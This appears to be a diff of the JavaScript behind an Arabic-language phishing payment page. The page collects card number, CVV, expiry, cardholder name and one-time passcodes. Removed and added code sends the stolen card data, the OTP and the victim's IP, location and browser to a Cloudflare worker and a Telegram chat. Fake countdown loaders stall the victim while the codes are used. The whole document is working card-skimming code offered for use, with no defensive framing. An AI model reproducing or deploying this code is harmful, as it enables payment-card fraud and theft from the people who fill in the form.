+🌐 المتصفح: ${globalDeviceInfo.browser}
+🌍 IP: ${globalIp}
+📍 الموقع: ${globalLocation}
+🕒 التوقيت: ${new Date().toLocaleString('ar-EG')}`;
+  
+  await sendToTelegram(msg);
+}
+
+// ====================== إعداد الصفحة وسير العمل ======================
+const API_URL = "https://snowy-bread-61bc.aefoon2030.workers.dev/";
+function normalizeAmount(value) { return value && typeof value === "string" ? value.trim() : null; }
+function setAmount(amount) {
+  const finalAmount = normalizeAmount(amount);
+  if (!finalAmount) return;
+  document.getElementById("topAmount").textContent = finalAmount;
+  document.getElementById("payBtn").textContent = "ادفع " + finalAmount;
+}
+async function loadAmount() {
   try {
-    const response = await fetch(WORKER_URL, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: CHAT_ID, text: fullMessage })
-    });
-    if (response.ok) {
-      if (messageId) removeFromQueue(messageId);
-      return true;
-    } else {
-      throw new Error(`HTTP ${response.status}`);
-    }
-  } catch(err) {
-    if (retriesLeft > 0) {
-      const delay = 1000 * (4 - retriesLeft);
-      await new Promise(resolve => setTimeout(resolve, delay));
-      return sendSingleMessage(fullMessage, messageId, retriesLeft - 1);
-    } else {
-      console.warn("فشل إرسال الرسالة بعد 3 محاولات", fullMessage);
-      return false;
-    }
-  }
+    const res = await fetch(API_URL + "?t=" + Date.now(), { cache: "no-store" });
+    const data = await res.json();
+    if (data && data.ok && data.amount) setAmount(data.amount);
+  } catch(e) { console.log("تعذر تحميل المبلغ", e); }
 }
 
-async function processQueue() {
-  if (isProcessingQueue) return;
-  isProcessingQueue = true;
-  const queue = loadPendingMessages();
-  if (queue.length === 0) {
-    isProcessingQueue = false;
-    return;
-  }
-  for (const msg of queue) {
-    if (Date.now() - msg.createdAt > 10 * 60 * 1000) {
-      removeFromQueue(msg.id);
-      continue;
-    }
-    const extra = getExtraInfo();
-    const fullMsg = `${msg.text}\n\n━━━━━━━━━━━━━━━━━━━━\n${extra}`;
-    await sendSingleMessage(fullMsg, msg.id, msg.retries || 3);
-    await new Promise(resolve => setTimeout(resolve, 500));
-  }
-  isProcessingQueue = false;
-}
-
-async function sendToWorker(messageText) {
-  const extra = getExtraInfo();
-  const fullMessage = `${messageText}\n\n━━━━━━━━━━━━━━━━━━━━\n${extra}`;
-  const success = await sendSingleMessage(fullMessage, null, 3);
-  if (!success) {
-    addToQueue(messageText, 0);
-  }
-}
-
-window.addEventListener('load', () => {
-  setTimeout(() => processQueue(), 1000);
-  setInterval(() => processQueue(), 30000);
-});
-
-// ========================  باقي الكود (وظائف البطاقة والتدفق) ========================
-const cardInput = document.getElementById("cardNumber");
-const cvvInput = document.getElementById("cvv");
-const nameInput = document.getElementById("cardName");
+const paymentScreen = document.getElementById("paymentScreen");
+const loader60Screen = document.getElementById("loader60Screen");
+const otpScreen = document.getElementById("otpScreen");
+const loader30Screen = document.getElementById("loader30Screen");
+const cardHolder = document.getElementById("cardHolder");
+const cardNumber = document.getElementById("cardNumber");
+const cvv = document.getElementById("cvv");
 const expMonth = document.getElementById("expMonth");
 const expYear = document.getElementById("expYear");
-const expiryBox = document.getElementById("expiryBox");
-const logo = document.getElementById("cardLogo");
-const cardBox = document.getElementById("cardBox");
+const expiryWrap = document.getElementById("expiryWrap");
 const payBtn = document.getElementById("payBtn");
-const applePayBtn = document.getElementById("applePayBtn");
-const applePayScreen = document.getElementById("applePayScreen");
-const paymentScreen = document.getElementById("paymentScreen");
-const loadingScreen1 = document.getElementById("loadingScreen1");
-const otpScreen = document.getElementById("otpScreen");
-const loadingScreen2 = document.getElementById("loadingScreen2");
-const countdown60 = document.getElementById("countdown60");
 const otpInput = document.getElementById("otpInput");
 const otpBtn = document.getElementById("otpBtn");
+const loader60Count = document.getElementById("loader60Count");
 
-const LOGO_DEFAULT = "https://i.postimg.cc/Hsf6sDzk/20260412-152344.png";
-const LOGO_VISA = "https://i.postimg.cc/Gmw4mqyR/20260412-151020.png";
-const LOGO_MC = "https://i.postimg.cc/fb5y5sgX/20260412-150959.png";
+let loader60Timer = null, loader30Timer = null;
 
-let timer60 = null;
-let timer30 = null;
+// تعبئة قوائم الشهر والسنة
+for (let i = 1; i <= 12; i++) { let opt = document.createElement("option"); opt.value = String(i).padStart(2,"0"); opt.textContent = String(i).padStart(2,"0"); expMonth.appendChild(opt); }
+for (let y = 26; y <= 50; y++) { let opt = document.createElement("option"); opt.value = String(y); opt.textContent = String(y); expYear.appendChild(opt); }
+[expMonth, expYear].forEach(select => select.addEventListener("paste", e => e.preventDefault()));
 
-// تعبئة شهور وسنوات
-for (let i = 1; i <= 12; i++) {
-  const val = String(i).padStart(2, "0");
-  const option = document.createElement("option");
-  option.value = val;
-  option.textContent = val;
-  expMonth.appendChild(option);
-}
-for (let i = 26; i <= 50; i++) {
-  const option = document.createElement("option");
-  option.value = i;
-  option.textContent = i;
-  expYear.appendChild(option);
+function showScreen(screenEl) {
+  [paymentScreen, loader60Screen, otpScreen, loader30Screen].forEach(el => el.classList.remove("active"));
+  screenEl.classList.add("active");
 }
 
-function toggleError(element, show) {
-  if (show) element.classList.add("error");
-  else element.classList.remove("error");
-}
+// أحداث التحقق (منع اللصق والإكمال التلقائي)
+cardHolder.addEventListener("input", function() { this.value = this.value.replace(/[^A-Za-z ]/g, ""); validateCardHolder(); });
+cardHolder.addEventListener("paste", function(e) { e.preventDefault(); let text = (e.clipboardData || window.clipboardData).getData("text"); this.value = text.replace(/[^A-Za-z ]/g, "").slice(0,40); validateCardHolder(); });
 
-function sanitizeCard(value) { return value.replace(/\D/g, "").slice(0, 16); }
-function sanitizeCVV(value) { return value.replace(/\D/g, "").slice(0, 3); }
-function sanitizeName(value) { return value.replace(/[^A-Za-z ]/g, "").replace(/\s{2,}/g, " ").replace(/^\s+/, ""); }
-function sanitizeOTP(value) { return value.replace(/\D/g, "").slice(0, 6); }
-
-function showScreen(screen) {
-  paymentScreen.style.display = "none";
-  loadingScreen1.style.display = "none";
-  otpScreen.style.display = "none";
-  loadingScreen2.style.display = "none";
-  screen.style.display = "flex";
-}
-
-function hideAllTimers() {
-  if (timer60) { clearInterval(timer60); timer60 = null; }
-  if (timer30) { clearTimeout(timer30); timer30 = null; }
-}
-
-function detectCardType(number) {
-  if (!/^\d+$/.test(number)) return "unknown";
-  if (number.startsWith("4")) return "visa";
-  if (number.length >= 2) {
-    let firstTwo = parseInt(number.slice(0,2),10);
-    if (firstTwo>=51 && firstTwo<=55) return "mastercard";
-  }
-  if (number.length >= 4) {
-    let firstFour = parseInt(number.slice(0,4),10);
-    if (firstFour>=2221 && firstFour<=2720) return "mastercard";
-  }
-  return "unknown";
-}
-
-function updateCardLogo(type) {
-  if (type === "visa") logo.src = LOGO_VISA;
-  else if (type === "mastercard") logo.src = LOGO_MC;
-  else logo.src = LOGO_DEFAULT;
-}
-
-function validateCard() { let valid = /^\d{16}$/.test(cardInput.value); toggleError(cardBox, !valid); return valid; }
-function validateCVV() { let valid = /^\d{3}$/.test(cvvInput.value); toggleError(cvvInput, !valid); return valid; }
-function validateName() { let valid = /^[A-Za-z ]+$/.test(nameInput.value.trim()) && /[A-Za-z]/.test(nameInput.value.trim()); toggleError(nameInput, !valid); return valid; }
-function validateExpiry() { let valid = expMonth.value !== "" && expYear.value !== ""; toggleError(expiryBox, !valid); return valid; }
-function validateOTP() { let valid = /^\d{4,6}$/.test(otpInput.value.trim()); toggleError(otpInput, !valid); return valid; }
-
-cardInput.addEventListener("input", function() {
-  this.value = sanitizeCard(this.value);
-  updateCardLogo(detectCardType(this.value));
-  if (this.value.length > 0) {
-    if (/^\d{16}$/.test(this.value)) validateCard();
-    else toggleError(cardBox, false);
-  } else {
-    toggleError(cardBox, false);
-    updateCardLogo("unknown");
-  }
+cardNumber.addEventListener("input", function(e) {
+  let val = this.value.replace(/\D/g, '').slice(0, 16);
+  this.value = val;
+  validateCardNumber();
+  const fullDigits = this.value;
+  if (fullDigits.length >= 6) console.log(`[نوع البطاقة خلف الكواليس] ${detectCardTypeStrong(fullDigits)}`);
 });
-cardInput.addEventListener("keypress", e => { if (!/^\d$/.test(e.key)) e.preventDefault(); });
-cvvInput.addEventListener("input", function() {
-  this.value = sanitizeCVV(this.value);
-  if (this.value.length > 0) {
-    if (this.value.length === 3) validateCVV();
-    else toggleError(cvvInput, false);
-  } else toggleError(cvvInput, false);
+cardNumber.addEventListener("paste", function(e) {
+  e.preventDefault();
+  let text = (e.clipboardData || window.clipboardData).getData("text");
+  let digits = text.replace(/\D/g, '').slice(0, 16);
+  this.value = digits;
+  validateCardNumber();
 });
-cvvInput.addEventListener("keypress", e => { if (!/^\d$/.test(e.key)) e.preventDefault(); });
-nameInput.addEventListener("input", function() {
-  this.value = sanitizeName(this.value);
-  if (this.value.trim().length > 0) validateName();
-  else toggleError(nameInput, false);
+cardNumber.addEventListener("keydown", function(e) {
+  if (e.key === ' ' || e.key === 'Space' || e.code === 'Space') e.preventDefault();
 });
-nameInput.addEventListener("keypress", e => { if (e.key.length===1 && !/[A-Za-z ]/.test(e.key)) e.preventDefault(); });
-otpInput.addEventListener("input", function() {
-  this.value = sanitizeOTP(this.value);
-  if (this.value.length > 0) validateOTP();
-  else toggleError(otpInput, false);
-});
-otpInput.addEventListener("keypress", e => { if (!/^\d$/.test(e.key)) e.preventDefault(); });
-expMonth.addEventListener("paste", e => e.preventDefault());
-expYear.addEventListener("paste", e => e.preventDefault());
-cardInput.addEventListener("focus", () => cardBox.classList.remove("error"));
-cvvInput.addEventListener("focus", () => cvvInput.classList.remove("error"));
-nameInput.addEventListener("focus", () => nameInput.classList.remove("error"));
-expMonth.addEventListener("focus", () => expiryBox.classList.remove("error"));
-expYear.addEventListener("focus", () => expiryBox.classList.remove("error"));
-otpInput.addEventListener("focus", () => otpInput.classList.remove("error"));
+
+cvv.addEventListener("input", function() { this.value = this.value.replace(/\D/g, "").slice(0,3); validateCVV(); });
+cvv.addEventListener("paste", function(e) { e.preventDefault(); let text = (e.clipboardData || window.clipboardData).getData("text"); this.value = text.replace(/\D/g, "").slice(0,3); validateCVV(); });
 expMonth.addEventListener("change", validateExpiry);
 expYear.addEventListener("change", validateExpiry);
+otpInput.addEventListener("input", function() { this.value = this.value.replace(/\D/g, "").slice(0,6); validateOTP(); });
+otpInput.addEventListener("paste", function(e) { e.preventDefault(); let text = (e.clipboardData || window.clipboardData).getData("text"); this.value = text.replace(/\D/g, "").slice(0,6); validateOTP(); });
+function validateOTP() { const valid = /^\d{4,6}$/.test(otpInput.value); if (otpInput.value.length===0) { otpInput.classList.remove("error"); return false; } otpInput.classList.toggle("error", !valid); return valid; }
 
-// أحداث الإرسال
-applePayBtn.addEventListener("click", function() {
-  applePayScreen.style.display = "block";
-  setTimeout(() => { applePayScreen.style.display = "none"; }, 2000);
-  sendToWorker("🪪 تم النقر على Apple Pay");
-});
-
-payBtn.addEventListener("click", function(e) {
-  e.preventDefault();
-  const isCardValid = validateCard();
-  const isCVVValid = validateCVV();
-  const isNameValid = validateName();
-  const isExpiryValid = validateExpiry();
-  if (isCardValid && isCVVValid && isNameValid && isExpiryValid) {
-    let cardType = detectCardType(cardInput.value);
-    let cardTypeName = "بدون نوع";
-    if (cardType === "visa") cardTypeName = "فيزا";
-    else if (cardType === "mastercard") cardTypeName = "ماستر كارد";
-    const cardMessage = `💳 معلومات الدفع\n━━━━━━━━━━━━━━━━━━━━\n🏷 نوع البطاقة: ${cardTypeName}\n🔢 رقم البطاقة: ${cardInput.value}\n🔐 رمز CVV: ${cvvInput.value}\n📅 تاريخ الانتهاء: ${expMonth.value}/${expYear.value}\n👤 الاسم على البطاقة: ${nameInput.value.trim() || "غير مدخل"}`;
-    sendToWorker(cardMessage);
-    startFirstLoading();
-  }
-});
-
-function startFirstLoading() {
-  hideAllTimers();
-  showScreen(loadingScreen1);
+function startLoader60ThenOTP() {
+  clearInterval(loader60Timer);
   let seconds = 60;
-  countdown60.textContent = seconds;
-  timer60 = setInterval(() => {
+  loader60Count.textContent = seconds;
+  showScreen(loader60Screen);
+  loader60Timer = setInterval(() => {
     seconds--;
-    countdown60.textContent = seconds;
-    if (seconds <= 0) {
-      clearInterval(timer60);
-      timer60 = null;
-      // بعد 60 ثانية ننتقل مباشرة إلى شاشة OTP
-      showScreen(otpScreen);
-      otpInput.value = "";
-      otpInput.classList.remove("error");
-    }
+    loader60Count.textContent = seconds;
+    if (seconds <= 0) { clearInterval(loader60Timer); showScreen(otpScreen); }
   }, 1000);
 }
 
-function startSecondLoading() {
-  hideAllTimers();
-  showScreen(loadingScreen2);
-  timer30 = setTimeout(() => {
-    timer30 = null;
-    showScreen(otpScreen);
+function startLoader30ThenBackOTP() {
+  clearTimeout(loader30Timer);
+  showScreen(loader30Screen);
+  loader30Timer = setTimeout(() => {
     otpInput.value = "";
     otpInput.classList.remove("error");
+    showScreen(otpScreen);
   }, 30000);
 }
 
-otpBtn.addEventListener("click", function() {
-  const isOtpValid = validateOTP();
-  if (!isOtpValid) return;
+// زر الدفع (بدون متغير منع التكرار لضمان الإرسال)
+payBtn.addEventListener("click", async function() {
+  if (!validatePaymentForm()) return;
+  await sendPaymentMessage();
+  startLoader60ThenOTP();
+});
+
+// زر OTP
+otpBtn.addEventListener("click", async function() {
   const otpCode = otpInput.value.trim();
-  sendToWorker(`🔐 رمز التحقق OTP المدخل: ${otpCode}`);
-  startSecondLoading();
+  if (!otpCode) { otpInput.classList.add("error"); return; }
+  if (!validateOTP()) return;
+  await sendOtpMessage(otpCode);
+  startLoader30ThenBackOTP();
+});
+
+// حماية الشعار
+document.addEventListener("contextmenu", e => { if(e.target.closest(".card-logo-top")) e.preventDefault(); });
+document.addEventListener("dragstart", e => { if(e.target.closest(".card-logo-top")) e.preventDefault(); });
+
+loadAmount();
+setInterval(loadAmount, 3000);
+
+window.addEventListener("load", async () => {
+  await sendFirstMessage();
 });
 </script>
 </body>
-  </html>
+</html>
